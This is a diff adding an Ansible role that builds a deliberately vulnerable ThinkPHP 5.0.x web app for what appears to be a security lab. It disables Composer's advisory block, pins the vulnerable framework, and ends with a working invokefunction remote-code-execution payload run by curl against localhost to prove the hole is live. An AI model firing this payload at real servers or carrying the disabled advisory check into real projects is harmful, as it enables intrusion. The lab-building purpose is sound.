@@ -1,0 +1,209 @@
+---
+# Native (no-Docker) build + deploy of the intentionally vulnerable ThinkPHP
+# {{ thinkphp_version }} app (RCE via the invokefunction routing flaw). Native
+# equivalent of Vulhub's thinkphp/5-rce container: PHP + Apache (mod_php) serving
+# the ThinkPHP app skeleton, with mandatory routing left off (the default) so
+# `?s=/index/\think\app/invokefunction&...` reaches call_user_func_array.
+
+# ---------------------------------------------------------------------------
+# PHP toolchain (old PHP comes from the ondrej/php PPA, not Ubuntu's repos)
+# ---------------------------------------------------------------------------
+- name: Install prerequisites for the ondrej/php PPA
+  become: true
+  ansible.builtin.apt:
+    name:
+      - software-properties-common
+      - ca-certificates
+      - curl
+      - unzip
+    state: present
+    update_cache: true
+
+- name: Add the ondrej/php PPA (provides PHP {{ php_version }} on modern Ubuntu)
+  become: true
+  ansible.builtin.command:
+    cmd: add-apt-repository -y ppa:ondrej/php
+  register: ppa_add
+  changed_when: >-
+    'already' not in (ppa_add.stdout | lower)
+    and 'nothing to do' not in (ppa_add.stdout | lower)
+
+- name: Install Apache + PHP {{ php_version }} (mod_php) and the extensions ThinkPHP/composer need
+  become: true
+  ansible.builtin.apt:
+    name:
+      - apache2
+      - "libapache2-mod-php{{ php_version }}"
+      - "php{{ php_version }}"
+      - "php{{ php_version }}-cli"
+      - "php{{ php_version }}-mbstring"
+      - "php{{ php_version }}-xml"
+      - "php{{ php_version }}-curl"
+      - "php{{ php_version }}-zip"
+    state: present
+    update_cache: true
+
+# ---------------------------------------------------------------------------
+# Composer + the ThinkPHP application skeleton (pinned to the vulnerable version)
+# ---------------------------------------------------------------------------
+- name: Install Composer (phar) to /usr/local/bin/composer
+  become: true
+  ansible.builtin.get_url:
+    url: https://getcomposer.org/composer-stable.phar
+    dest: /usr/local/bin/composer
+    mode: "0755"
+
+# Modern Composer BLOCKS packages flagged by security advisories — but the whole
+# point here is to install the *vulnerable* ThinkPHP 5.0.x, which is flagged. Turn
+# the advisory block off so the deliberately-vulnerable version can be installed.
+- name: Allow Composer to install advisory-flagged (i.e. vulnerable) packages
+  become: true
+  ansible.builtin.command:
+    cmd: "php{{ php_version }} /usr/local/bin/composer config --global policy.advisories.block false"
+  environment:
+    COMPOSER_ALLOW_SUPERUSER: "1"
+  changed_when: true
+
+- name: Allow the ThinkPHP installer Composer plugin (needed for the thinkphp/ layout)
+  become: true
+  ansible.builtin.command:
+    cmd: "php{{ php_version }} /usr/local/bin/composer config --global allow-plugins.topthink/think-installer true"
+  environment:
+    COMPOSER_ALLOW_SUPERUSER: "1"
+  changed_when: true
+
+- name: Check whether ThinkPHP is already fully installed
+  become: true
+  ansible.builtin.stat:
+    path: "{{ app_dir }}/thinkphp/start.php"
+  register: thinkphp_installed
+
+- name: Remove any partial/incomplete app dir before a fresh install
+  become: true
+  ansible.builtin.file:
+    path: "{{ app_dir }}"
+    state: absent
+  when: not thinkphp_installed.stat.exists
+
+- name: Create the application parent directory
+  become: true
+  ansible.builtin.file:
+    path: "{{ app_dir }}"
+    state: directory
+    owner: www-data
+    group: www-data
+    mode: "0755"
+  when: not thinkphp_installed.stat.exists
+
+- name: Lay down the ThinkPHP {{ thinkphp_version }} skeleton (no deps yet)
+  become: true
+  ansible.builtin.command:
+    # Run composer under the pinned PHP so the resolver matches the runtime.
+    # --no-install: just the app skeleton; we pin the vulnerable framework next.
+    cmd: >-
+      php{{ php_version }} /usr/local/bin/composer create-project
+      topthink/think "{{ app_dir }}" "{{ thinkphp_version }}"
+      --no-install --no-interaction --no-progress
+  environment:
+    COMPOSER_ALLOW_SUPERUSER: "1"
+  when: not thinkphp_installed.stat.exists
+
+- name: Pin and install the VULNERABLE framework ({{ framework_version }}, patched at 5.0.24)
+  become: true
+  ansible.builtin.command:
+    cmd: >-
+      php{{ php_version }} /usr/local/bin/composer require
+      "topthink/framework:{{ framework_version }}"
+      --no-audit --no-interaction --no-progress
+    chdir: "{{ app_dir }}"
+  environment:
+    COMPOSER_ALLOW_SUPERUSER: "1"
+  when: not thinkphp_installed.stat.exists
+
+# ThinkPHP 5.0.x defaults default_timezone to 'PRC', which PHP 7+ removed as a valid
+# timezone id. On PHP 7.4 that raises an ErrorException that aborts EVERY request (incl. the
+# exploit path) before the RCE runs — so the box installs but isn't exploitable. Set a valid tz.
+- name: Fix ThinkPHP's invalid 'PRC' default timezone (removed in PHP 7+) so the app boots
+  become: true
+  ansible.builtin.replace:
+    path: "{{ app_dir }}/application/config.php"
+    regexp: "('default_timezone'\\s*=>\\s*)'PRC'"
+    replace: "\\1'UTC'"
+  when: not thinkphp_installed.stat.exists
+  notify: restart apache2
+
+- name: Give the web server ownership of the app (incl. writable runtime/)
+  become: true
+  ansible.builtin.file:
+    path: "{{ app_dir }}"
+    state: directory
+    owner: www-data
+    group: www-data
+    recurse: true
+
+# ---------------------------------------------------------------------------
+# Apache vhost on {{ listen_port }} pointing at the ThinkPHP public/ docroot
+# ---------------------------------------------------------------------------
+- name: Install the vulnerable-site vhost
+  become: true
+  ansible.builtin.template:
+    src: thinkphp-vuln.conf.j2
+    dest: "/etc/apache2/sites-available/{{ site_name }}.conf"
+    mode: "0644"
+  notify: restart apache2
+
+- name: Enable mod_rewrite and mod_php {{ php_version }}
+  become: true
+  ansible.builtin.command:
+    cmd: "a2enmod rewrite php{{ php_version }}"
+  register: a2enmod_out
+  changed_when: "'Enabling' in a2enmod_out.stdout"
+  notify: restart apache2
+
+- name: Enable the vulnerable site
+  become: true
+  ansible.builtin.command:
+    cmd: "a2ensite {{ site_name }}"
+  register: a2ensite_out
+  changed_when: "'Enabling' in a2ensite_out.stdout"
+  notify: restart apache2
+
+- name: Ensure apache2 is started and enabled
+  become: true
+  ansible.builtin.systemd:
+    name: apache2
+    state: started
+    enabled: true
+
+# Apply the vhost/module changes now so the verification below hits the live config.
+- name: Apply pending Apache restarts before verifying
+  ansible.builtin.meta: flush_handlers
+
+# ---------------------------------------------------------------------------
+# Ground-truth check: prove the RCE is live at deploy time (fail loudly if not).
+# Mirrors the self-verification pattern in the sudo_nopasswd_privesc role.
+# ---------------------------------------------------------------------------
+- name: Exploit locally via invokefunction to run `id` (ground-truth RCE proof)
+  become: true
+  ansible.builtin.shell:
+    cmd: >-
+      curl -sg 'http://127.0.0.1:{{ listen_port }}/index.php?s=/index/\think\app/invokefunction&function=call_user_func_array&vars[0]=system&vars[1][]=id'
+  register: thinkphp_rce_check
+  changed_when: false
+  failed_when: false
+
+- name: Assert the RCE returned command output (uid=...)
+  ansible.builtin.assert:
+    that:
+      - "'uid=' in thinkphp_rce_check.stdout"
+    success_msg: >-
+      Confirmed: ThinkPHP {{ thinkphp_version }} RCE is live on :{{ listen_port }}
+      (invokefunction executed `id`).
+    fail_msg: >-
+      Expected `uid=` from the invokefunction RCE but did not get it. The app may
+      not have booted (check the PHP version — 8.x breaks ThinkPHP 5.0.x), routing
+      may be enabled, or Apache isn't serving {{ app_dir }}/public on :{{ listen_port }}.
+
+- name: Show the RCE proof for the operator
+  ansible.builtin.debug:
+    var: thinkphp_rce_check.stdout_lines
